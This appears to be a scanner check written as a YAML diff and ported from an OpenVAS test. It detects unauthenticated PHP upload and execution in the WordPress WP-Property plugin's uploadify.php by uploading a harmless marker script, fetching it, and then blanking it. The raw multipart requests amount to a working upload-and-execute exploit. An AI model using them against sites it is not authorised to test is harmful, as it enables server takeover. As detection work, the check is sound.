@@ -1,0 +1,121 @@
+# WordPress WP-Property plugin — unauthenticated file upload = PHP code execution
+#
+# third-party/uploadify/uploadify.php of the WP-Property plugin accepts an upload without a login and stores it
+# in the folder named by the request (the plugin's own uploadify directory), where a .php file is run by the
+# web server.
+#
+# Detection (QoD 97, intrusive: one small file is uploaded, then overwritten by an empty one): under the web
+# root, /wordpress and /wp, POST a multipart upload (parts "Filedata" and "folder") to
+# <dir>/wp-content/plugins/wp-property/third-party/uploadify/uploadify.php with a random .php name and the
+# content <?php print "NOCTIS".(A*B); die; ?> (A, B random); it must answer 200. Then GET
+# <dir>/wp-content/plugins/wp-property/third-party/uploadify/<name> must return NOCTIS<A*B>. Only a server
+# that runs the uploaded file computes the product.
+#
+# Ported from OpenVAS/Greenbone NVT 2012/gb_wordpress_wp_property_file_upload_vuln.nasl (GPL-2.0-only); same
+# requests (the tail of the source is truncated in the backlog issue: the cleanup, which uploads an empty
+# content under the same name, is reproduced from the visible structure). Deviation (benign proof): the NASL
+# uploads phpinfo(); this feed prints a computed marker.
+uid: 2fb09bf3-7f85-4533-a5a2-0e328c77e154
+name: "WordPress WP-Property uploadify.php unauthenticated upload and PHP code execution"
+description: |
+  The third-party/uploadify/uploadify.php script of the WordPress WP-Property plugin accepts file uploads
+  without any login and stores them in a web-served directory, so an uploaded PHP file can be run.
+
+  This check uploads a small PHP file whose output is the product of two random numbers, requests it from the
+  plugin directory, and reports the issue when the reply holds the product, which only a server running the
+  uploaded file can compute. The uploaded file is then overwritten with empty content.
+cves: []
+severity: critical
+category: rce
+confidence_base: 0.30
+tags: [wordpress, wp-property, file-upload, rce, php, intrusive]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+# Source: OpenVAS/Greenbone NASL 2012/gb_wordpress_wp_property_file_upload_vuln.nasl (GPL-2.0-only)
+
+steps:
+  - id: gen-marker
+    action: script
+    store_as: sc
+    code: |
+      let a = rand_int(1000, 9999);
+      let b = rand_int(1000, 9999);
+      let file = "noctis" + rand_hex(6) + ".php";
+      let boundary = "---------------------------4827543632391";
+      let code = "<?php print \"NOCTIS\".(" + a + "*" + b + "); die; ?>";
+      #{ want: "NOCTIS" + (a * b), file: file, boundary: boundary, code: code }
+
+  - id: init-up
+    action: set_var
+    var_name: up
+    var_value: {connected: false, banner: ""}
+    loop:
+      var: dir
+      over: ["", "/wordpress", "/wp"]
+
+  - id: init-run
+    action: set_var
+    var_name: run
+    var_value: {connected: false, banner: ""}
+
+  - id: build
+    action: script
+    store_as: bq
+    code: |
+      let folder = dir + "/wp-content/plugins/wp-property/third-party/uploadify/";
+      let part = |content| "--" + sc.boundary + "\r\nContent-Disposition: form-data; name=\"Filedata\"; filename=\"" + sc.file + "\";\r\nContent-Type: application/octet-stream\r\n\r\n" + content + "\r\n--" + sc.boundary + "\r\nContent-Disposition: form-data; name=\"folder\"\r\n\r\n" + folder + "\r\n--" + sc.boundary + "--\r\n";
+      let up_body = part.call(sc.code);
+      let clean_body = part.call("");
+      #{ up_req: "Content-Length: " + up_body.len() + "\r\n\r\n" + up_body,
+         clean_req: "Content-Length: " + clean_body.len() + "\r\n\r\n" + clean_body }
+
+  - id: upload
+    action: tcp_connect
+    port: "{{port}}"
+    send: "POST {{dir}}/wp-content/plugins/wp-property/third-party/uploadify/uploadify.php HTTP/1.1\r\nHost: {{target_host}}\r\nContent-Type: multipart/form-data; boundary={{sc.boundary}}\r\nConnection: close\r\n{{bq.up_req}}"
+    timeout_secs: 10
+    store_as: up
+
+  - id: uploaded
+    action: script
+    store_as: u
+    code: |
+      #{ ok: up.connected && type_of(up.banner) == "string" && ereg("^HTTP/1\\.[01] 200", up.banner) }
+
+  - id: run-file
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/wp-content/plugins/wp-property/third-party/uploadify/{{sc.file}} HTTP/1.1\r\nHost: {{target_host}}\r\nConnection: close\r\n\r\n"
+    timeout_secs: 10
+    condition: "u.ok"
+    store_as: run
+
+  - id: cleanup
+    action: tcp_connect
+    port: "{{port}}"
+    send: "POST {{dir}}/wp-content/plugins/wp-property/third-party/uploadify/uploadify.php HTTP/1.1\r\nHost: {{target_host}}\r\nContent-Type: multipart/form-data; boundary={{sc.boundary}}\r\nConnection: close\r\n{{bq.clean_req}}"
+    timeout_secs: 10
+    condition: "u.ok"
+    store_as: cleaned
+
+  - id: verdict
+    action: script
+    store_as: v
+    code: |
+      #{ ok: u.ok && run.connected && type_of(run.banner) == "string" && stridx(run.banner, sc.want) >= 0 }
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "WordPress WP-Property uploadify.php unauthenticated upload and PHP code execution"
+        description: "A PHP file uploaded to the WP-Property uploadify.php script without any login was served and run from the plugin directory, and the reply returned the product of two random numbers computed by the server: arbitrary PHP can be uploaded and run. The uploaded test file was overwritten with empty content afterwards."
+        remediation: "Remove or update the WP-Property plugin, and delete leftover files from wp-content/plugins/wp-property/third-party/uploadify/."
+        confidence_delta: 0.65
+        qod: 97
+        evidence: "POST {{dir}}/wp-content/plugins/wp-property/third-party/uploadify/uploadify.php stored an upload, and GET {{dir}}/wp-content/plugins/wp-property/third-party/uploadify/{{sc.file}} returned {{sc.want}}"
+      stop: true
